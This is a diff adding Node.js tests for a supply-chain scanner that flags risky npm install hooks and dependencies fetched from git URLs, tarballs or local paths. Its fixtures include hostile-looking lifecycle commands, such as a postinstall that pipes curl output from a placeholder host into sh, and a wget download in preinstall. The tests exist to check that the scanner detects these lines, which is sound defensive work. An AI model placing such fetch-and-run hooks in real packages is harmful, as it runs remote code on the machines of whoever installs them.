@@ -1,0 +1,159 @@
+import test from 'node:test';
+import assert from 'node:assert/strict';
+import { byRule, scanTree } from './helpers.mjs';
+
+test('supply-chain/lifecycle-script flags curl piped to sh in postinstall', async (t) => {
+  const pkg = JSON.stringify({
+    name: 'demo',
+    scripts: {
+      postinstall: 'curl -fsSL https://example.com/install.sh | sh',
+    },
+  }, null, 2);
+  const result = await scanTree(t, { 'package.json': `${pkg}\n` });
+  const findings = byRule(result, 'supply-chain/lifecycle-script');
+  assert.equal(findings.length, 1);
+  assert.equal(findings[0].line, 4);
+  assert.equal(findings[0].column, 20);
+  assert.equal(findings[0].severity, 'error');
+  assert.equal(findings[0].cwe, 'CWE-829');
+  assert.match(findings[0].message, /postinstall/);
+});
+
+test('supply-chain/lifecycle-script flags wget in preinstall', async (t) => {
+  const pkg = JSON.stringify({
+    name: 'demo',
+    scripts: {
+      preinstall: 'wget -q https://example.com/setup.sh -O setup.sh',
+    },
+  }, null, 2);
+  const result = await scanTree(t, { 'packages/app/package.json': `${pkg}\n` });
+  const findings = byRule(result, 'supply-chain/lifecycle-script');
+  assert.equal(findings.length, 1);
+  assert.equal(findings[0].line, 4);
+  assert.match(findings[0].message, /curl or wget/);
+});
+
+test('supply-chain/lifecycle-script flags node -e in install', async (t) => {
+  const pkg = JSON.stringify({
+    name: 'demo',
+    scripts: {
+      install: 'node -e "process.exit(0)"',
+    },
+  }, null, 2);
+  const result = await scanTree(t, { 'package.json': `${pkg}\n` });
+  const findings = byRule(result, 'supply-chain/lifecycle-script');
+  assert.equal(findings.length, 1);
+  assert.equal(findings[0].line, 4);
+  assert.match(findings[0].message, /inline JavaScript/);
+});
+
+test('supply-chain/lifecycle-script flags calls to scripts outside the repository', async (t) => {
+  const pkg = JSON.stringify({
+    name: 'demo',
+    scripts: {
+      postinstall: 'node ../shared/bootstrap.js',
+    },
+  }, null, 2);
+  const result = await scanTree(t, { 'package.json': `${pkg}\n` });
+  const findings = byRule(result, 'supply-chain/lifecycle-script');
+  assert.equal(findings.length, 1);
+  assert.match(findings[0].message, /outside the repository/);
+});
+
+test('supply-chain/lifecycle-script allows a local build script in postinstall', async (t) => {
+  const pkg = JSON.stringify({
+    name: 'demo',
+    scripts: {
+      postinstall: 'node ./scripts/build.js',
+    },
+  }, null, 2);
+  const result = await scanTree(t, { 'package.json': `${pkg}\n` });
+  assert.equal(byRule(result, 'supply-chain/lifecycle-script').length, 0);
+});
+
+test('supply-chain/lifecycle-script stays clean when no lifecycle scripts exist', async (t) => {
+  const pkg = JSON.stringify({
+    name: 'demo',
+    scripts: {
+      build: 'node -e "console.log(1)"',
+      test: 'curl -fsSL https://example.com | sh',
+    },
+  }, null, 2);
+  const result = await scanTree(t, { 'package.json': `${pkg}\n` });
+  assert.equal(byRule(result, 'supply-chain/lifecycle-script').length, 0);
+});
+
+test('supply-chain/lifecycle-script ignores malformed package.json files', async (t) => {
+  const result = await scanTree(t, { 'package.json': '{ not valid json' });
+  assert.equal(byRule(result, 'supply-chain/lifecycle-script').length, 0);
+});
+
+test('supply-chain/git-url-dependency flags git URLs, HTTP tarballs, file paths, and GitHub shorthands', async (t) => {
+  const pkg = [
+    '{',
+    '  "name": "demo",',
+    '  "dependencies": {',
+    '    "from-git": "git+https://github.com/example-org/pkg.git#main",',
+    '    "from-git-proto": "git://github.com/example-org/other.git",',
+    '    "from-http": "http://example.com/pkg-1.0.0.tgz",',
+    '    "from-https": "https://example.com/pkg-1.0.0.tgz",',
+    '    "from-shorthand": "example-org/example-pkg"',
+    '  },',
+    '  "devDependencies": {',
+    '    "local-lib": "file:../local-lib"',
+    '  },',
+    '  "optionalDependencies": {',
+    '    "opt-shorthand": "example-org/opt-pkg#v1.2.3"',
+    '  },',
+    '  "peerDependencies": {',
+    '    "peer-git": "github:example-org/peer-pkg"',
+    '  }',
+    '}',
+    '',
+  ].join('\n');
+
+  const result = await scanTree(t, { 'apps/web/package.json': pkg });
+  const findings = byRule(result, 'supply-chain/git-url-dependency');
+
+  assert.equal(findings.length, 8);
+  assert.equal(findings[0].severity, 'warning');
+  assert.equal(findings[0].cwe, 'CWE-1357');
+  assert.equal(findings[0].line, 4);
+  assert.equal(findings[0].column, 17);
+  assert.match(findings[0].message, /from-git/);
+  assert.match(findings[2].message, /from-http/);
+  assert.match(findings[4].message, /from-shorthand/);
+  assert.match(findings[5].message, /local-lib/);
+  assert.match(findings[6].message, /opt-shorthand/);
+  assert.match(findings[7].message, /peer-git/);
+});
+
+test('supply-chain/git-url-dependency ignores semver ranges and workspace protocol', async (t) => {
+  const pkg = JSON.stringify(
+    {
+      name: 'clean-app',
+      dependencies: {
+        express: '^4.21.0',
+        '@types/node': '~20.19.0',
+        'exact-pkg': '1.2.3',
+        'range-pkg': '>=1.0.0 <2.0.0',
+        'internal-core': 'workspace:*',
+        'internal-ui': 'workspace:^1.0.0',
+        'aliased-pkg': 'npm:@scope/pkg@^1.0.0',
+      },
+      devDependencies: {
+        vitest: '^3.0.0',
+      },
+    },
+    null,
+    2,
+  );
+
+  const result = await scanTree(t, { 'package.json': `${pkg}\n` });
+  assert.equal(byRule(result, 'supply-chain/git-url-dependency').length, 0);
+});
+
+test('supply-chain/git-url-dependency handles malformed JSON without throwing', async (t) => {
+  const result = await scanTree(t, { 'package.json': '{ "dependencies": \n' });
+  assert.equal(byRule(result, 'supply-chain/git-url-dependency').length, 0);
+});
